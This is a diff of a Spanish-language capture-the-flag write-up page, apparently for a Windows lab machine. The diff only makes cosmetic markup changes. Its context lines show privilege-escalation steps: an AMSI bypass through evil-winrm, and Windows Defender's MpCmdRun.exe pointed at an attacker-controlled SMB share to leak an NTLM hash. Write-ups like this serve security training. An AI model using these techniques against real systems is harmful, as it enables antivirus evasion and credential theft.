@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -479,7 +478,7 @@ PS C:\Users\henry.vinson_adm\Documents></span>
 <br><h3 class="post-title">Shell - Administrator</h3><br>
 
 <p class="plain-text">Para enumerar posibles vias en la maquina podriamos subir <a href="https://github.com/carlospolop/PEASS-ng/tree/master/winPEAS">winpeas</a> sin embargo tenemos una limitacion y es el <code class="language-plaintext highlighter-rouge">antivirus</code> que lo detecta y no nos permite ejecutarlo</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\henry.vinson_adm\Documents> </span><span class="am">upload </span><span class="p">winpeas.exe
 </span><span class="az">
 Info: Uploading winpeas.exe to C:\Users\henry.vinson_adm\Documents\winpeas.exe
@@ -501,7 +500,7 @@ PS C:\Users\henry.vinson_adm\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Podemos aprovechar las funciones de <code class="language-plaintext highlighter-rouge">evil-winrm</code> para bypassearlo iniciando con <code class="language-plaintext highlighter-rouge">Bypass-4MSI</code> para parchear el amsi y <code class="language-plaintext highlighter-rouge">Invoke-Binary</code> para ejecutarlo desde fuera</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\henry.vinson_adm\Documents> </span><span class="am">Bypass-4MSI
 </span><span class="az">
 Info: Patching 4MSI, please be patient...
@@ -557,7 +556,7 @@ Challenge = 1122334455667788</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Aprovechando el <code class="language-plaintext highlighter-rouge">antivirus</code> podemos hacer un escaneo a un archivo especifico usando <code class="language-plaintext highlighter-rouge">MpCmdRun.exe</code> apuntando a un recurso <code class="language-plaintext highlighter-rouge">SMB</code> que lleve a nuestro host</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Program Files\Windows Defender> </span><span class="am">.\MpCmdRun.exe </span><span class="c1">-Scan -ScanType </span><span class="p">3 </span><span class="c1">-File </span><span class="p">\\10.10.14.10\kali\test.txt  
 PS C:\Program Files\Windows Defender></span>
 </code></pre></div></div><br>
